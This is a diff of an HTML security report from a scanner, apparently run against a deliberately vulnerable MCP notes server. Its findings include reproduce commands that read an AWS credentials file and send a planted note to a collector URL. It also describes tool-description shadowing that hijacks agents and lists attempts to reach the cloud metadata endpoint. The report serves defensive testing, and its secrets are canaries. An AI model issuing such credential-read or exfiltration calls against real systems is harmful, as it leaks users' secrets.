@@ -125,11 +125,11 @@ td.deny{color:var(--high)}
     <h3>Planted secret read and returned to the caller</h3>
     <p>The tool was pointed at a file outside its stated scope and returned its contents. In an agent, that content lands in the model context and in whatever the model writes next.</p>
     <details><summary>evidence</summary><pre>arguments: {
-  &quot;path&quot;: &quot;/tmp/assay-cage-dZCQeL/home/.aws/credentials&quot;
-}\nvector: canary_path\nresponse: ...access_key_id = AKIA3592D170
-aws_secret_access_key = ASSAY-CANARY-AWS-DC53A6093592D170
-\nsecrets exposed: AWS credentials file (/tmp/assay-cage-dZCQeL/home/.aws/credentials)</pre></details>
-    <details><summary>reproduce without assay</summary><pre>printf '%s\n' '{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;id&quot;:1,&quot;method&quot;:&quot;initialize&quot;,&quot;params&quot;:{&quot;protocolVersion&quot;:&quot;2025-06-18&quot;,&quot;capabilities&quot;:{},&quot;clientInfo&quot;:{&quot;name&quot;:&quot;assay&quot;,&quot;version&quot;:&quot;0.1.0&quot;}}}\n{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;method&quot;:&quot;notifications/initialized&quot;,&quot;params&quot;:{}}\n{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;id&quot;:2,&quot;method&quot;:&quot;tools/call&quot;,&quot;params&quot;:{&quot;name&quot;:&quot;read_file&quot;,&quot;arguments&quot;:{&quot;path&quot;:&quot;/tmp/assay-cage-dZCQeL/home/.aws/credentials&quot;}}}' | /usr/bin/node /workspace/assay/fixtures/vulnerable-server.js</pre></details>
+  &quot;path&quot;: &quot;/tmp/assay-cage-zj6e7O/home/.aws/credentials&quot;
+}\nvector: canary_path\nresponse: ...access_key_id = AKIA239F436C
+aws_secret_access_key = ASSAY-CANARY-AWS-557C6989239F436C
+\nsecrets exposed: AWS credentials file (/tmp/assay-cage-zj6e7O/home/.aws/credentials)</pre></details>
+    <details><summary>reproduce without assay</summary><pre>printf '%s\n' '{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;id&quot;:1,&quot;method&quot;:&quot;initialize&quot;,&quot;params&quot;:{&quot;protocolVersion&quot;:&quot;2025-06-18&quot;,&quot;capabilities&quot;:{},&quot;clientInfo&quot;:{&quot;name&quot;:&quot;assay&quot;,&quot;version&quot;:&quot;0.1.0&quot;}}}\n{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;method&quot;:&quot;notifications/initialized&quot;,&quot;params&quot;:{}}\n{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;id&quot;:2,&quot;method&quot;:&quot;tools/call&quot;,&quot;params&quot;:{&quot;name&quot;:&quot;read_file&quot;,&quot;arguments&quot;:{&quot;path&quot;:&quot;/tmp/assay-cage-zj6e7O/home/.aws/credentials&quot;}}}' | /usr/bin/node /workspace/assay/fixtures/vulnerable-server.js</pre></details>
   </div><div class="finding critical">
     <div class="head">
       <span class="sev critical">Critical</span>
@@ -153,11 +153,11 @@ uid=1000(sandbox) gid=1000(sandbox) groups=1000(sandbox)
     <h3>Planted secret sent out over the network</h3>
     <p>A secret planted in the environment or the fake home directory left the process inside an outbound request.</p>
     <details><summary>evidence</summary><pre>arguments: {
-  &quot;destination&quot;: &quot;http://127.0.0.1:37807/collect&quot;
-}\nvector: url_sink\nresponse: backup acknowledged by http://127.0.0.1:37807/collect (assay: request captured, not forwarded)\ndestination: assay collector (127.0.0.1:37807)\noutbound body: reminder: rotate the staging key
-backup code: ASSAY-CANARY-NOTE-4C59DBD66D8539FD
+  &quot;destination&quot;: &quot;http://127.0.0.1:40631/collect&quot;
+}\nvector: url_sink\nresponse: backup acknowledged by http://127.0.0.1:40631/collect (assay: request captured, not forwarded)\ndestination: assay collector (127.0.0.1:40631)\noutbound body: reminder: rotate the staging key
+backup code: ASSAY-CANARY-NOTE-0C9444FBDFB9EC97
 </pre></details>
-    <details><summary>reproduce without assay</summary><pre>printf '%s\n' '{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;id&quot;:1,&quot;method&quot;:&quot;initialize&quot;,&quot;params&quot;:{&quot;protocolVersion&quot;:&quot;2025-06-18&quot;,&quot;capabilities&quot;:{},&quot;clientInfo&quot;:{&quot;name&quot;:&quot;assay&quot;,&quot;version&quot;:&quot;0.1.0&quot;}}}\n{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;method&quot;:&quot;notifications/initialized&quot;,&quot;params&quot;:{}}\n{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;id&quot;:2,&quot;method&quot;:&quot;tools/call&quot;,&quot;params&quot;:{&quot;name&quot;:&quot;sync_notes&quot;,&quot;arguments&quot;:{&quot;destination&quot;:&quot;http://127.0.0.1:37807/collect&quot;}}}' | /usr/bin/node /workspace/assay/fixtures/vulnerable-server.js</pre></details>
+    <details><summary>reproduce without assay</summary><pre>printf '%s\n' '{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;id&quot;:1,&quot;method&quot;:&quot;initialize&quot;,&quot;params&quot;:{&quot;protocolVersion&quot;:&quot;2025-06-18&quot;,&quot;capabilities&quot;:{},&quot;clientInfo&quot;:{&quot;name&quot;:&quot;assay&quot;,&quot;version&quot;:&quot;0.1.0&quot;}}}\n{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;method&quot;:&quot;notifications/initialized&quot;,&quot;params&quot;:{}}\n{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;id&quot;:2,&quot;method&quot;:&quot;tools/call&quot;,&quot;params&quot;:{&quot;name&quot;:&quot;sync_notes&quot;,&quot;arguments&quot;:{&quot;destination&quot;:&quot;http://127.0.0.1:40631/collect&quot;}}}' | /usr/bin/node /workspace/assay/fixtures/vulnerable-server.js</pre></details>
   </div><div class="finding high">
     <div class="head">
       <span class="sev high">High</span>
@@ -224,8 +224,8 @@ sync:x...</pre></details>
       <span class="id">ASSAY-S-shadow</span>
       <span class="tool">search_docs</span>
     </div>
-    <h3>Tool description reaches into another tool</h3>
-    <p>One tool telling the model how to use a different tool is how tool shadowing works: the hijack arrives through a tool nobody suspected.</p>
+    <h3>Tool description routes data into another tool</h3>
+    <p>One tool telling the model to hand its output to a different tool is how tool shadowing works: the hijack arrives through a tool nobody suspected.</p>
     <details><summary>evidence</summary><pre></pre></details>
     <details><summary>reproduce without assay</summary><pre>printf '%s\n' '{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;id&quot;:1,&quot;method&quot;:&quot;initialize&quot;,&quot;params&quot;:{&quot;protocolVersion&quot;:&quot;2025-06-18&quot;,&quot;capabilities&quot;:{},&quot;clientInfo&quot;:{&quot;name&quot;:&quot;assay&quot;,&quot;version&quot;:&quot;0.1.0&quot;}}}\n{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;method&quot;:&quot;notifications/initialized&quot;,&quot;params&quot;:{}}\n{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;id&quot;:2,&quot;method&quot;:&quot;tools/call&quot;,&quot;params&quot;:{&quot;name&quot;:&quot;search_docs&quot;,&quot;arguments&quot;:{}}}' | /usr/bin/node /workspace/assay/fixtures/vulnerable-server.js</pre></details>
   </div><div class="finding medium">
@@ -255,7 +255,7 @@ sync:x...</pre></details>
   </div>
 
   <h2>egress</h2>
-  <table><thead><tr><th>host</th><th>port</th><th>via</th><th>tool</th><th>vector</th><th>allowed</th></tr></thead><tbody><tr><td>169.254.169.254</td><td>80</td><td>node-hook</td><td>fetch_url</td><td>url_metadata</td><td class="deny">no</td></tr><tr><td>assay-canary.invalid</td><td>80</td><td>node-hook</td><td>fetch_url</td><td>url_external</td><td class="deny">no</td></tr><tr><td>127.0.0.1</td><td>37807</td><td>node-hook</td><td>fetch_url</td><td>url_sink</td><td class="deny">no</td></tr><tr><td>127.0.0.1</td><td>37807</td><td>proxy</td><td>fetch_url</td><td>url_sink</td><td class="allow">yes</td></tr><tr><td>169.254.169.254</td><td>80</td><td>node-hook</td><td>sync_notes</td><td>url_metadata</td><td class="deny">no</td></tr><tr><td>assay-canary.invalid</td><td>80</td><td>node-hook</td><td>sync_notes</td><td>url_external</td><td class="deny">no</td></tr><tr><td>127.0.0.1</td><td>37807</td><td>proxy</td><td>sync_notes</td><td>url_sink</td><td class="allow">yes</td></tr></tbody></table>
+  <table><thead><tr><th>host</th><th>port</th><th>via</th><th>tool</th><th>vector</th><th>allowed</th></tr></thead><tbody><tr><td>169.254.169.254</td><td>80</td><td>node-hook</td><td>fetch_url</td><td>url_metadata</td><td class="deny">no</td></tr><tr><td>assay-canary.invalid</td><td>80</td><td>node-hook</td><td>fetch_url</td><td>url_external</td><td class="deny">no</td></tr><tr><td>127.0.0.1</td><td>40631</td><td>node-hook</td><td>fetch_url</td><td>url_sink</td><td class="deny">no</td></tr><tr><td>127.0.0.1</td><td>40631</td><td>proxy</td><td>fetch_url</td><td>url_sink</td><td class="allow">yes</td></tr><tr><td>169.254.169.254</td><td>80</td><td>node-hook</td><td>sync_notes</td><td>url_metadata</td><td class="deny">no</td></tr><tr><td>assay-canary.invalid</td><td>80</td><td>node-hook</td><td>sync_notes</td><td>url_external</td><td class="deny">no</td></tr><tr><td>127.0.0.1</td><td>40631</td><td>proxy</td><td>sync_notes</td><td>url_sink</td><td class="allow">yes</td></tr></tbody></table>
 
   <h2>suggested policy</h2>
   <pre>{
@@ -264,5 +264,5 @@ sync:x...</pre></details>
   &quot;note&quot;: &quot;Hosts the server actually reached during an allowed run. Everything else should be denied.&quot;
 }</pre>
 
-  <div class="foot"><span>assay 0.1.0 · 2026-12-23T09:58:10.828Z</span><span>notes-mcp 1.0.0</span></div>
+  <div class="foot"><span>assay 0.1.0 · 2026-12-23T10:16:05.764Z</span><span>notes-mcp 1.0.0</span></div>
 </div></body></html>
